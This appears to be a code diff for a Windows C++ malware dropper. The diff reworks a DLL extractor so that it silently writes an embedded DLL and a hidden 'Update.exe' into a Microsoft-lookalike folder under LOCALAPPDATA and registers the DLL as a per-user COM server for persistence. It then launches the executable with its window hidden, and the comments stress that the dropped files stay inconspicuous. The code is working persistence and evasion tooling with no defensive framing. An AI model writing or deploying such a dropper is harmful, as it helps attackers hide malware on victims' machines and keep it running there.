@@ -1,38 +1,38 @@
 #include <windows.h>
+#include <shlobj.h>       // for SHGetFolderPathA (if you prefer CSIDL)
 #include <iostream>
+#include <string>
 #include "resource.h"
 
-// Change this to match the exact name your proxy DLL needs to have
+// Names for the dropped files (can be anything, but stay inconspicuous)
 const char* TARGET_DLL_NAME = "ClipboardServer.dll";
+const char* TARGET_EXE_NAME = "Update.exe";   // choose something fitting
 
 // Hard‑coded CLSID – change to your own GUID
 const char* CLSID_GUID = "{B3FE7F3F-B175-4159-A2DC-0F7F6606A878}";
 
 // ------------------------------------------------------------
-// 1. Drop the embedded DLL to the current directory
+// 1. Drop a single resource to a given file path
 // ------------------------------------------------------------
-bool DropEmbeddedDLL() {
-    HRSRC hResInfo = FindResourceA(NULL, MAKEINTRESOURCEA(IDR_EMBEDDED_DLL), RT_RCDATA);
-    if (!hResInfo) {
-        std::cerr << "Failed to find resource. Error: " << GetLastError() << std::endl;
-        return false;
-    }
+bool DropResourceToFile(int resourceID, const char* fullPath) {
+    // Find the resource in the current module (the dropper EXE) and return a handle to it. RT_RCDATA is used for arbitrary binary data.
+    HRSRC hResInfo = FindResourceA(NULL, MAKEINTRESOURCEA(resourceID), RT_RCDATA);
+    if (!hResInfo) return false;
 
+    // This takes the handle from the previous step and actually loads the resource data into the program's physical memory.
     HGLOBAL hResData = LoadResource(NULL, hResInfo);
-    if (!hResData) {
-        std::cerr << "Failed to load resource. Error: " << GetLastError() << std::endl;
-        return false;
-    }
+    if (!hResData) return false;
 
+    // Despite the name "Lock," in modern 32-bit and 64-bit Windows, this simply returns a direct memory pointer (pBuffer) to the first byte of the loaded resource data.
     LPVOID pBuffer = LockResource(hResData);
-    DWORD dwSize = SizeofResource(NULL, hResInfo);
-    if (!pBuffer || dwSize == 0) {
-        std::cerr << "Failed to lock resource or size is zero." << std::endl;
-        return false;
-    }
 
+    // This calculates exactly how large the embedded file is in bytes, so the program knows exactly how much data to write to the disk.
+    DWORD dwSize = SizeofResource(NULL, hResInfo);
+    if (!pBuffer || dwSize == 0) return false;
+
+    // Create or overwrite the target file on disk. GENERIC_WRITE allows writing, and CREATE_ALWAYS ensures that if the file already exists, it will be replaced.
     HANDLE hFile = CreateFileA(
-        TARGET_DLL_NAME,
+        fullPath,
         GENERIC_WRITE,
         0,
         NULL,
@@ -41,12 +41,11 @@ bool DropEmbeddedDLL() {
         NULL
     );
 
-    if (hFile == INVALID_HANDLE_VALUE) {
-        std::cerr << "Failed to create target file. Error: " << GetLastError() << std::endl;
-        return false;
-    }
+    if (hFile == INVALID_HANDLE_VALUE) return false;
 
     DWORD dwBytesWritten = 0;
+
+    // WriteFile: This dumps the data from memory (pBuffer) into the newly created file. It uses dwSize to know exactly when to stop.
     BOOL bSuccess = WriteFile(hFile, pBuffer, dwSize, &dwBytesWritten, NULL);
     CloseHandle(hFile);
 
@@ -54,10 +53,9 @@ bool DropEmbeddedDLL() {
 }
 
 // ------------------------------------------------------------
-// 2. Register the DLL under HKCU\Software\Classes\CLSID\<GUID>
+// 2. Register the DLL for COM under HKCU
 // ------------------------------------------------------------
 bool RegisterCOMServer(const char* dllFullPath) {
-    // Build the full registry path for the InprocServer32 key
     std::string regPath = "Software\\Classes\\CLSID\\";
     regPath += CLSID_GUID;
     regPath += "\\InprocServer32";
@@ -74,98 +72,103 @@ bool RegisterCOMServer(const char* dllFullPath) {
         &hKey,
         NULL
     );
+    if (lResult != ERROR_SUCCESS) return false;
 
+    lResult = RegSetValueExA(hKey, NULL, 0, REG_SZ,
+                             (const BYTE*)dllFullPath,
+                             (DWORD)(strlen(dllFullPath) + 1));
     if (lResult != ERROR_SUCCESS) {
-        std::cerr << "Failed to create/open registry key. Error: " << lResult << std::endl;
-        return false;
-    }
-
-    // Set the (Default) value to the full DLL path
-    lResult = RegSetValueExA(
-        hKey,
-        NULL,                // NULL means the default value
-        0,
-        REG_SZ,
-        (const BYTE*)dllFullPath,
-        (DWORD)(strlen(dllFullPath) + 1)
-    );
-
-    if (lResult != ERROR_SUCCESS) {
-        std::cerr << "Failed to set default value. Error: " << lResult << std::endl;
         RegCloseKey(hKey);
         return false;
     }
 
-    // Set the ThreadingModel value to "Both"
     const char* threadingModel = "Both";
-    lResult = RegSetValueExA(
-        hKey,
-        "ThreadingModel",
-        0,
-        REG_SZ,
-        (const BYTE*)threadingModel,
-        (DWORD)(strlen(threadingModel) + 1)
-    );
-
-    if (lResult != ERROR_SUCCESS) {
-        std::cerr << "Failed to set ThreadingModel value. Error: " << lResult << std::endl;
-        RegCloseKey(hKey);
-        return false;
-    }
-
+    lResult = RegSetValueExA(hKey, "ThreadingModel", 0, REG_SZ,
+                             (const BYTE*)threadingModel,
+                             (DWORD)(strlen(threadingModel) + 1));
     RegCloseKey(hKey);
-    return true;
+    return (lResult == ERROR_SUCCESS);
 }
 
 // ------------------------------------------------------------
-// 3. Helper to get the full path of the dropped DLL
+// 3. Build the target directory path: %LOCALAPPDATA%\Microsoft\<uniqueFolder>
 // ------------------------------------------------------------
-std::string GetDLLFullPath() {
-    char fullPath[MAX_PATH] = { 0 };
-    // GetFullPathNameA converts a relative path to an absolute one
-    DWORD length = GetFullPathNameA(TARGET_DLL_NAME, MAX_PATH, fullPath, NULL);
-    if (length == 0 || length >= MAX_PATH) {
-        return "";
+bool GetUniqueDropFolder(std::string& outFolder) {
+    // Get %LOCALAPPDATA%
+    char localAppData[MAX_PATH] = {0};
+    if (GetEnvironmentVariableA("LOCALAPPDATA", localAppData, MAX_PATH) == 0)
+        return false;
+
+    std::string base = std::string(localAppData) + "\\Microsoft\\";
+
+    // Legitimate‑looking folder names – all would appear normal next to
+    // Microsoft's own folders (Edge, Teams, Office, etc.)
+    const char* candidateFolders[] = {
+        "Updates",
+        "Cache",
+        "Installer",
+        "MicrosoftEdge",
+        "Credentials",
+        "WebCache",
+        "Spooler",
+        "IdentityCRL",
+        "SystemCertificates",
+        "Vault"                       // <-- add more if you like
+    };
+
+    for (int i = 0; i < _countof(candidateFolders); i++) {
+        std::string fullPath = base + candidateFolders[i];
+
+        if (CreateDirectoryA(fullPath.c_str(), NULL)) {
+            // Successfully created – we own this folder
+            outFolder = fullPath;
+            return true;
+        } else {
+            // If the folder already exists, try the next name
+            if (GetLastError() == ERROR_ALREADY_EXISTS) {
+                continue;
+            } else {
+                // Any other error (access denied, path too long, etc.)
+                return false;
+            }
+        }
     }
-    return std::string(fullPath);
+
+    // Exhausted all candidate names without success
+    return false;
 }
 
 // ------------------------------------------------------------
 // Main entry point
 // ------------------------------------------------------------
+int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
+    // 1. Create the unique drop folder under %LOCALAPPDATA%\Microsoft
+    std::string dropFolder;
+    if (!GetUniqueDropFolder(dropFolder)) {
+        // Could not create a folder – exit silently
+        return 1;
+    }
 
-// silent execution without console window
+    // 2. Construct full paths for the DLL and EXE
+    std::string dllPath = dropFolder + "\\" + TARGET_DLL_NAME;
+    std::string exePath = dropFolder + "\\" + TARGET_EXE_NAME;
 
-// int main() 
-int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int)
-{
-    // std::cout << "Extracting embedded dependency..." << std::endl;
+    // 3. Drop both embedded payloads
+    if (!DropResourceToFile(IDR_EMBEDDED_DLL, dllPath.c_str())) {
+        return 2;
+    }
+    if (!DropResourceToFile(IDR_EMBEDDED_EXE, exePath.c_str())) {
+        // DLL already dropped; you may want to clean up or just proceed
+        return 3;
+    }
 
-    DropEmbeddedDLL();
+    // 4. Register the COM server from the new location
+    if (!RegisterCOMServer(dllPath.c_str())) {
+        return 4;
+    }
 
-    // if (!DropEmbeddedDLL()) {
-    //     std::cerr << "Extraction failed." << std::endl;
-    //     return 1;
-    // }
+    // If you wanted to launch the EXE now, you could:
+    ShellExecuteA(NULL, "open", exePath.c_str(), NULL, NULL, SW_HIDE);
 
-    // std::cout << "Successfully dropped " << TARGET_DLL_NAME << " into the current directory." << std::endl;
-
-    // Get the absolute path of the DLL we just wrote
-    std::string dllPath = GetDLLFullPath();
-    // if (dllPath.empty()) {
-    //     std::cerr << "Failed to obtain full DLL path." << std::endl;
-    //     return 1;
-    // }
-
-    //std::cout << "Registering COM server under HKCU for CLSID " << CLSID_GUID << "..." << std::endl;
-
-    RegisterCOMServer(dllPath.c_str());
-
-    // if (!RegisterCOMServer(dllPath.c_str())) {
-    //     std::cerr << "COM registration failed." << std::endl;
-    //     return 1;
-    // }
-
-    // std::cout << "COM server registered successfully." << std::endl;
     return 0;
 }
